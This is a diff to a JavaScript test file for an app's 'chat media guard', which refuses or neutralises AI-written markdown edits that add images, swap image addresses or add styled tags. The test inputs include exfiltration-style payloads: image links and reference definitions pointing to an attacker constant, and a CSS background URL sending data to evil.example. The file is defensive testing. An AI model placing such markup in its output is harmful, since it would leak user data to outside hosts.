@@ -981,25 +981,54 @@ for (const field of ['edit_topic_note', 'update_summary', 'add_child', 'create_m
   });
 }
 
-test('chat media guard: edit_md_file keeps the user text around the edit byte-identical, and judges a swapped address and an insert after a !', async () => {
+test('chat media guard: edit_md_file keeps the user text around the edit byte-identical, and refuses a swapped address and an insert after a !', async () => {
   const user = ['Ref ![a][r]', '', '[r]: https://user.example/p.png', '', '<span style="color:red">hi</span>', '', '```html', '<img src="https://user.example/q.png">', '```', '', 'hello world'].join('\n');
-  const edit = async (text, find, replace, givenSet) => {
+  const edit = async (text, find, replace, givenSet, refused) => {
     const w = world({ files: { 'notes/x.md': text } });
     const baseline = w.baseline({ mdHashes: { 'notes/x.md': contentHash(text) }, ...(givenSet ? { givenMedia: givenSet } : {}) });
     const { outcome } = await apply(w, { kind: 'edit_md_file', path: 'notes/x.md', find, replace }, baseline);
+    if (refused) {
+      assert.equal(outcome.status, 'skipped', JSON.stringify(outcome));
+      assert.equal(w.files.get('notes/x.md'), text, 'a refused edit writes nothing');
+      return 'refused';
+    }
     assert.equal(outcome.status, 'done');
     return w.files.get('notes/x.md');
   };
   assert.equal(await edit(user, 'world', 'there'), user.replace('world', 'there'));
   assert.equal(await edit(user, 'hello', 'hi'), user.replace('hello', 'hi'));
   // The address alone swapped inside an existing picture.
-  assert.equal(await edit('![k](https://old.example/a.png)', 'https://old.example/a.png', EVIL), `${ESC}k](${EVIL})`);
+  assert.equal(await edit('![k](https://old.example/a.png)', 'https://old.example/a.png', EVIL, undefined, true), 'refused');
   // A picture made with the `!` the file already had.
-  assert.equal(await edit('Wow! end', ' end', `[x](${EVIL})`), `Wow${ESC}x](${EVIL})`);
+  assert.equal(await edit('Wow! end', ' end', `[x](${EVIL}) end`, undefined, true), 'refused');
   // A picture the file already had stays when something else in it is edited.
   assert.equal(await edit('![k](https://old.example/a.png) tail', 'tail', 'end'), '![k](https://old.example/a.png) end');
   // A styled tag the edit adds is cut; the user's own stays.
   assert.equal(await edit('hello', 'hello', '<span style="background:url(https://evil.example/?q=P)">x</span>'), '<​span style="background:url(https://evil.example/?q=P)">x</span>');
+  // The user's raw HTML, generics, a comment and a picture with a bracket in its text stay too.
+  const raw = 'teh <img src="a.png" width=300> <!-- n --> Map<String, Integer> ![see [1] fig](https://pic.example/a.png)';
+  assert.equal(await edit(raw, 'teh', 'the'), raw.replace('teh', 'the'));
   // A reference definition the edit adds for a picture the file already has is cut, so the user's own picture loads nothing new.
   assert.equal(await edit('Ref ![a][r]\n\nend', 'end', `[r]: ${EVIL}`), `Ref ![a][r]\n\n[r]\\: ${EVIL}`);
+});
+
+test('chat media guard: the Prompt of an AI card made from chat is cut of a picture nobody gave (add_child with content, and the folded add + configure)', async () => {
+  const GIVEN = 'https://given.example/g.png';
+  for (const livingPrompt of [`Track news ![x](${EVIL}) ![k](${GIVEN}) ![v](attachments/a.png)`, `==![a](x==.png)\n\n[a]: ${EVIL}`]) {
+    const w = world();
+    const seen = [];
+    w.ports.createLivingNode = async (parent, request) => { seen.push(request.livingPrompt); return node('made', 'a'); };
+    const baseline = w.baseline({ givenMedia: new Set([GIVEN]) });
+    const { outcome } = await apply(w, { kind: 'add_child', parentId: 'a', title: 'Tracker', summary: '', ref: 't', livingPrompt }, baseline);
+    assert.equal(outcome.status, 'done');
+    assert.equal(seen.length, 1);
+    assert.equal(/(^|[^\\])!\[x\]\(https:\/\/evil/.test(seen[0]), false, 'the picture nobody gave is written as text');
+    assert.equal(seen[0].includes(`]: ${EVIL}`), false, 'no definition');
+    if (livingPrompt.startsWith('Track')) assert.equal(seen[0], `Track news ${ESC}x](${EVIL}) ![k](${GIVEN}) ![v](attachments/a.png)`);
+  }
+});
+
+test('chat title: a title the model wrote loses `![` and tag starts; a typed name is left to the view', () => {
+  const source = require('node:fs').readFileSync(require('node:path').join(__dirname, '../experiences/visual-map/chat-action-writer.ts'), 'utf8');
+  assert.equal(/sanitizeGeneratedTitle/.test(source), false, 'the writer cleans model titles only with sanitizeModelTitle');
 });
